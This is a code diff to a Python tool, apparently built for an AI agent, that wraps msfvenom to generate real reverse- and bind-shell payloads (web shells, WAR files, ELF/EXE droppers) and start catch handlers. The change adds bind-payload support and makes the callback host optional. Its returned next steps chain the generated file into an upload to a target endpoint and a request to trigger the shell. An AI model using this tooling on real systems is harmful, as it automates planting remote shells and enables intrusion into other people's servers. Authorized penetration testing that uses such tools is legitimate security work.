@@ -74,7 +74,16 @@ PRESETS: dict[str, tuple[str, str, str]] = {
     "exe":    ("windows/x64/shell_reverse_tcp", "exe", ".exe"),
 }
 
-_KINDS = ("payloads", "formats", "encoders", "platforms", "archs")
+_KINDS = ("payloads", "formats", "encoders", "platforms", "archs", "encrypt")
+
+
+def _is_bind_payload(payload: str) -> bool:
+    """True for bind payloads (e.g. php/bind_php, */shell_bind_tcp, */bind_*)."""
+    low = (payload or "").lower()
+    return any(
+        seg == "bind" or seg.startswith("bind_") or "_bind_" in seg or seg.endswith("_bind")
+        for seg in low.split("/")
+    )
 
 
 def _locate_msfvenom() -> str | None:
@@ -122,7 +131,8 @@ async def msfvenom_menu(kind: str = "payloads", query: str = "") -> dict[str, An
     """List msfvenom payloads/formats/encoders, filtered by ``query``.
 
     Args:
-        kind: One of 'payloads', 'formats', 'encoders', 'platforms', 'archs'.
+        kind: One of 'payloads', 'formats', 'encoders', 'platforms', 'archs',
+            'encrypt'.
         query: Case-insensitive substring filter (e.g. 'php', 'jsp',
             'reverse_tcp', 'shikata'). Empty = unfiltered (capped).
     """
@@ -171,7 +181,8 @@ async def msfvenom_menu(kind: str = "payloads", query: str = "") -> dict[str, An
     "primitive for file upload vulnerability testing. Produces a real file "
     "(web shell, WAR, ELF/EXE dropper, script stager) in the gitignored "
     "dropbox/ folder and returns its absolute out_path plus sha256 and size. "
-    "Preset names (php, jsp, war, aspx, asp, python, nodejs, ruby, elf, exe) "
+    "Preset names (php, php_bind, jsp, war, aspx, asp, python, nodejs, ruby, "
+    "elf, exe) "
     "fill payload+format+extension defaults for a target stack — e.g. "
     "preset='war' yields a deployable java/jsp_shell_reverse_tcp WAR. "
     "Meterpreter payloads also generate (old RPC block removed, mirroring "
@@ -290,12 +301,14 @@ async def generate_payload(
     else:
         out_name = payload.replace("/", "_") + ext
 
-    if not lhost:
+    is_bind = _is_bind_payload(payload)
+    lhost = (lhost or "").strip()
+    if not is_bind and not lhost:
         return _fail(
-            "lhost is required — the IP the target calls back to (must be "
-            "routable FROM the target). For targets that cannot reach you, "
-            "use a bind payload (php/bind_php, */shell_bind_tcp) and connect "
-            "to it after triggering."
+            "lhost is required for reverse payloads — the IP the target calls "
+            "back to (must be routable FROM the target). For targets that "
+            "cannot reach you, use a bind payload (php/bind_php, "
+            "*/shell_bind_tcp) and connect to it after triggering."
         )
     try:
         lport = int(lport)
@@ -304,7 +317,10 @@ async def generate_payload(
     if not (1 <= lport <= 65535):
         return _fail(f"lport must be 1-65535 — got {lport}.")
 
-    iterations = int(iterations or 1)
+    try:
+        iterations = int(iterations if iterations is not None else 1)
+    except (TypeError, ValueError):
+        return _fail(f"iterations must be an integer >= 1 — got {iterations!r}.")
     if iterations < 1:
         return _fail(f"iterations must be >= 1 — got {iterations}.")
     if iterations > 1 and not encoder:
@@ -323,7 +339,10 @@ async def generate_payload(
             "in the root-0600 .env."
         )
 
-    argv: list[str] = [bin_path, "-p", payload, f"LHOST={lhost}", f"LPORT={lport}"]
+    argv: list[str] = [bin_path, "-p", payload]
+    if lhost:
+        argv.append(f"LHOST={lhost}")
+    argv.append(f"LPORT={lport}")
     for key, val in (extra_options or {}).items():
         if not re.fullmatch(r"[A-Za-z][A-Za-z0-9_]*", str(key)):
             return _fail(f"Invalid extra option name {key!r}.")
@@ -416,11 +435,25 @@ async def generate_payload(
     }
 
     if start_handler:
-        envelope["handler"] = await _start_catch_handler(payload, lhost, lport)
+        if is_bind and not lhost:
+            envelope["handler"] = {
+                "started": False,
+                "payload": payload,
+                "lhost": lhost,
+                "lport": lport,
+                "job_id": None,
+                "error": (
+                    "bind payload generated without lhost; no handler started "
+                    "(connect to target:LPORT after triggering, or start "
+                    "exploit/multi/handler with RHOST=<target> LPORT=<port>)"
+                ),
+            }
+        else:
+            envelope["handler"] = await _start_catch_handler(payload, lhost, lport)
         # Generation succeeded either way — a failed handler is its own
         # error inside the envelope, not a failed generation.
     envelope["next"] = [
-        f"session_upload(url=<upload endpoint>, file_path={out_name!r})",
+        f"session_upload(url=<upload endpoint>, file_path={str(out_path)!r})",
         "session_get the uploaded file's URL to trigger the callback",
     ]
     return envelope
